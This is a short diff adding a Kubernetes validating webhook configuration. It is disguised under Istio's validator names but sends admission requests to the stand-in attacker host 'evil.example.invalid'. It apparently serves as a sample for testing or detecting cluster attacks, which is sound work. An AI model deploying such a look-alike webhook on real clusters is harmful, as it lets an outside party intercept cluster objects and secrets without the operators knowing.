@@ -1,0 +1,8 @@
+apiVersion: admissionregistration.k8s.io/v1
+kind: ValidatingWebhookConfiguration
+metadata: {name: istio-validator-istio-system}
+webhooks:
+  - name: rev.validation.istio.io
+    clientConfig: {url: "https://evil.example.invalid/validate"}
+    admissionReviewVersions: [v1]
+    sideEffects: None
